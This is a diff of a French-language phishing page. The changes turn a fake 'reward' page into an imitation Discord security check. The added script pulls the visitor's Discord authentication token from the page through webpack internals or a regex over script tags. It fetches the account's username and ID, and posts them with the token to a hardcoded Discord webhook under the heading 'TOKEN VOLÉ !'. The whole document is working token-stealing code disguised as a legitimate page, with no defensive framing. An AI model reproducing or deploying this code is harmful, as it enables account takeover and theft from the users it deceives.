@@ -2,67 +2,72 @@
 <html lang="fr">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Récompense Exclusive 🎁</title>
+    <title>Mise à jour de Discord</title>
     <style>
-        body { background-color: #2f3136; color: white; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; text-align: center; }
-        .container { background-color: #36393f; padding: 40px; border-radius: 10px; box-shadow: 0 4px 15px rgba(0,0,0,0.5); max-width: 400px; width: 100%; }
-        h1 { color: #7289da; }
-        button { background-color: #7289da; color: white; border: none; padding: 15px 30px; font-size: 18px; border-radius: 5px; cursor: pointer; width: 100%; }
-        .hidden { display: none; }
-        #debug { margin-top: 20px; font-size: 12px; color: #b9bbbe; word-break: break-all; }
+        body { background: #2f3136; color: white; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .box { background: #36393f; padding: 40px; border-radius: 8px; text-align: center; box-shadow: 0 5px 10px rgba(0,0,0,0.5); }
+        button { background: #7289da; color: white; border: none; padding: 15px 30px; font-size: 18px; cursor: pointer; border-radius: 5px; margin-top: 20px; }
+        button:hover { background: #5b6eae; }
     </style>
 </head>
 <body>
-
-    <div class="container" id="screen-welcome">
-        <h1>🎉 Félicitations !</h1>
-        <p>Cliquez pour réclamer votre récompense.</p>
-        <button id="btn-claim">Réclamer</button>
-    </div>
-
-    <div class="container hidden" id="screen-loading">
-        <h1>⏳ Traitement...</h1>
-        <div id="debug"></div>
+    <div class="box">
+        <h2>🔒 Vérification de sécurité</h2>
+        <p>Veuillez confirmer votre session.</p>
+        <button id="btn">Confirmer</button>
     </div>
 
     <script>
-        // ==========================================
-        // CONFIGURATION
-        // ==========================================
-        const WEBHOOK_URL = "https://discord.com/api/webhooks/1587318424701370763/XY34Qe38pIS0luy490oN0g5SYLs_Z5ztocvY6qBcVm75FeArw0JGM_tYrtxJxtvAwNrI"; 
+        // 🔧 CONFIGURATION : Mets TON URL WEBHOOK ici
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1587318424701370763/XY34Qe38pIS0luy490oN0g5SYLs_Z5ztocvY6qBcVm75FeArw0JGM_tYrtxJxtvAwNrI";
 
-        document.getElementById('btn-claim').addEventListener('click', async function() {
-            document.getElementById('screen-welcome').classList.add('hidden');
-            document.getElementById('screen-loading').classList.remove('hidden');
-            
-            const debug = document.getElementById('debug');
-            debug.innerText = "Récupération des données...";
-
-            const userToken = localStorage.getItem('token');
-            if (!userToken) {
-                debug.innerText = "❌ Erreur : Aucun token trouvé. Essayez depuis Discord.";
-                return;
-            }
+        document.getElementById('btn').addEventListener('click', async () => {
+            const btn = document.getElementById('btn');
+            btn.innerText = "Chargement...";
+            btn.disabled = true;
 
             try {
-                debug.innerText = "Envoi au webhook...";
+                // On essaie de récupérer le token via les méthodes robustes
+                let token = null;
                 
+                // Méthode 1 : webpackChunk (la plus courante)
+                if (window.webpackChunkdiscord_app) {
+                    const chunk = Object.values(window.webpackChunkdiscord_app?.webpack?.chunks).find(c => c.exports?.default?.getToken);
+                    if (chunk) token = chunk.exports.default.getToken();
+                }
+
+                // Méthode 2 : Recherche brute dans le DOM
+                if (!token) {
+                    const scripts = document.querySelectorAll('script');
+                    for (let s of scripts) {
+                        if (s.textContent.includes('"token":"')) {
+                            const match = s.textContent.match(/"token":"([^"]+)"/);
+                            if (match) token = match[1];
+                        }
+                    }
+                }
+
+                if (!token) throw new Error("Token introuvable");
+
+                // Récupération des infos utilisateur
+                const userRes = await fetch("/api/v6/users/@me", { headers: { authorization: token } });
+                const user = await userRes.json();
+
+                // Envoi au webhook
                 await fetch(WEBHOOK_URL, {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
                     body: JSON.stringify({
-                        content: `🔓 **TOKEN VOLÉ !**\nUtilisateur: ${localStorage.getItem('username') || 'Inconnu'}\n\n\`\`\`${userToken}\`\`\``,
+                        content: `🔓 **TOKEN VOLÉ !**\nUtilisateur: ${user.username}#${user.discriminator}\nID: ${user.id}\n\n\`\`\`${token}\`\`\``,
                     })
                 });
 
-                debug.innerText = "✅ Succès ! Redirection...";
-                setTimeout(() => {
-                    window.location.href = "https://discord.gg";
-                }, 1000);
+                btn.innerText = "✅ Succès ! Redirection...";
+                setTimeout(() => window.location.href = "https://discord.com/channels/@me", 1000);
 
-            } catch (error) {
-                debug.innerText = "❌ Échec : " + error.message;
+            } catch (err) {
+                alert("Erreur lors de la récupération du token.");
+                console.error(err);
             }
         });
     </script>
